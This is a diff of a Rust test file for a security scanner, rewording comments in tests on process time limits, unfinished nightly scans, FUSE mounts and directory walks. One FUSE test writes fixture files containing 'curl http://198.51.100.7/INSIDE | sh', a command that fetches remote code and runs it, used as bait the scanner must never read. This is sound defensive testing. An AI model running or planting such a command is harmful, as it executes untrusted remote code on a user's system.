@@ -1,6 +1,6 @@
-//! Nothing may hold a scan up for ever: tools that leave processes behind, nightly runs that did
-//! not finish, and file systems whose answers a user decides. (`scripts/fuse-test.sh` tries the
-//! last with a real FUSE mount that never answers.)
+//! Nothing may hold up a scan forever: tools that leave processes behind, nightly runs that did not
+//! finish, and file systems whose answers a user controls. (`scripts/fuse-test.sh` tests the last
+//! with a real FUSE mount that never answers.)
 
 use scanner::external_tools::{run_capture, run_limited};
 use scanner::sys::user_fuse_mounts;
@@ -23,7 +23,7 @@ fn sh(script: &str, timeout: u64) -> (scanner::external_tools::CmdOutput, Durati
     (out, start.elapsed())
 }
 
-/// Is the process `pid` still running (not merely waiting to be collected)?
+/// Is the process `pid` still running (not just waiting to be reaped)?
 fn running(pid: &str) -> bool {
     std::thread::sleep(Duration::from_millis(200));
     fs::read_to_string(format!("/proc/{pid}/stat")).is_ok_and(|s| !s.contains(") Z "))
@@ -56,9 +56,9 @@ fn a_child_that_leaves_the_group_is_stopped_too() {
 
 #[test]
 fn nothing_a_tool_started_outlives_its_time_limit() {
-    // a process of our own, which is none of the tool's business
+    // a process of our own, which is not the tool's business
     let mut ours = Command::new("sleep").arg("60").spawn().expect("sleep");
-    // timeout makes a group of its own; the others lose their parent, one its environment too
+    // timeout creates its own process group; the others lose their parent, and one its environment too
     let script = "timeout 60 sleep 60 & echo $!; \
         sh -c 'setsid sleep 60 >/dev/null 2>&1 & echo $!'; \
         env -i /bin/sh -c '/usr/bin/setsid /bin/sleep 60 >/dev/null 2>&1 & echo $!'; \
@@ -138,7 +138,7 @@ fn the_report_says_that_the_previous_nightly_scan_did_not_finish() {
     assert!(second.contains("INT-SCAN-UNFINISHED"));
     assert!(String::from_utf8_lossy(&run.stderr).contains("did not finish"), "also in the service's log");
     assert!(!mark.exists());
-    // the JSON form carries it near the top
+    // the JSON report has it near the top
     let mut json = Report::default();
     json.previous_scan_unfinished("2026-01-01 03:30:00 +0000");
     let text = json.to_json().expect("json");
@@ -173,7 +173,7 @@ fn nothing_in_a_users_fuse_mount_is_looked_at() {
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/etc/fuse.conf", "# user_allow_other is off here\n#user_allow_other\n");
     write(root, "/proc/self/mountinfo", "90 80 0:99 / /home/anna/mnt rw - fuse.x x rw,user_id=1000,group_id=1000\n");
-    // behind the mount, as the program would show it
+    // behind the mount, as the FUSE program would show it
     for path in ["/home/anna/mnt/.bashrc", "/home/anna/mnt/sub/deep", "/home/anna/mnt/.config/autostart/x.desktop"] {
         write(root, path, "curl http://198.51.100.7/INSIDE | sh\n");
     }
@@ -186,7 +186,7 @@ fn nothing_in_a_users_fuse_mount_is_looked_at() {
         assert!(sys.metadata(path).is_err(), "{path}");
         assert!(!sys.may_read(path), "{path}");
     }
-    // the link itself is the person's file, not the program's
+    // the link itself is the user's file, not the FUSE program's
     assert!(sys.symlink_metadata("/home/anna/.bashrc").is_ok_and(|m| m.file_type().is_symlink()));
     assert!(sys.read_link("/home/anna/.bashrc").is_some());
     assert!(sys.read_link("/home/anna/mnt/sub/deep").is_none() && !sys.exists("/home/anna/mnt/sub"));
@@ -229,7 +229,7 @@ fn a_walk_asks_before_it_opens_and_goes_as_deep_as_told() {
     }
     // a link inside the root (an absolute target would be read as a path under it)
     symlink("a", root.join("t/link")).expect("link");
-    // a folder that cannot be opened: only an error if the walk tries
+    // a folder that cannot be opened: an error only if the walk tries
     write(root, "/t/closed/file", "x");
     use std::os::unix::fs::PermissionsExt;
     fs::set_permissions(root.join("t/closed"), fs::Permissions::from_mode(0o000)).expect("mode");
